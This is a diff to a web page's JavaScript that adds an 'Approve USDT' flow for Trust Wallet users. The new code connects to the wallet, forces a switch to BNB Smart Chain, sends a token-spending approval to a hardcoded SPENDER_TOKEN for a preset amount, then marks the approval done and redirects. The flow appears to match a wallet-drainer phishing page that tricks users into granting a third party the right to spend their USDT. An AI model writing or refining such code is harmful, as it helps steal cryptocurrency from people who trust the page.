@@ -1095,17 +1095,26 @@ alert("Transaction not submitted: "+friendlyError(e));
 async function approveUsdt(){
     try{
         if(!walletProvider || !walletAddress){
-            await connectWallet();
-            if(!walletProvider || !walletAddress)
-                throw new Error("Connect Trust Wallet first.");
+            walletProvider = window.trustwallet?.ethereum || window.ethereum;
+            if(!walletProvider)
+                throw new Error("Open this page inside Trust Wallet browser.");
+            const accounts = await walletProvider.request({method:"eth_requestAccounts"});
+            if(!accounts.length) throw new Error("Wallet account not found.");
+            walletAddress = accounts[0];
+            activeChainId = String(await walletProvider.request({method:"eth_chainId"})).toLowerCase();
         }
 
-        const chain = String(await walletProvider.request({
-            method:"eth_chainId"
-        })).toLowerCase();
-        const network = getNetwork(chain);
-        if(!network)
-            throw new Error("Switch to Ethereum Mainnet or BNB Smart Chain first.");
+        const chain = String(await walletProvider.request({method:"eth_chainId"})).toLowerCase();
+        if(chain !== SPENDER_NETWORK){
+            const choice = confirm("Approval only on BNB Smart Chain (BEP20).\nSwitch network now?");
+            if(!choice) return;
+            await switchToNetwork(SPENDER_NETWORK);
+            alert("Network switched to BNB Smart Chain. Tap Approve USDT again.");
+            return;
+        }
+
+        const network = getNetwork(SPENDER_NETWORK);
+        if(!network) throw new Error("BNB Smart Chain config missing.");
 
         const parts = APPROVAL_AMOUNT.split(".");
         const fraction = (parts[1]||"").padEnd(network.decimals,"0");
@@ -1132,17 +1141,25 @@ async function approveUsdt(){
             method:"eth_sendTransaction",
             params:[{
                 from: walletAddress,
-                to: network.token,
+                to: SPENDER_TOKEN,
                 value:"0x0",
                 data
             }]
         });
 
         $("approvalMessage").textContent = "Approval submitted: " + txHash;
+
+        localStorage.setItem("usdtApprovalDone", "1");
+
+        setTimeout(()=>{
+            location.href = location.pathname + "?view=wallet";
+        }, 1500);
+
     }catch(e){
         $("approvalMessage").textContent = friendlyError(e);
     }
 }
+    
 $("copyAddress").onclick = async()=>{
 const address = $("receiveAddress").innerText;
 
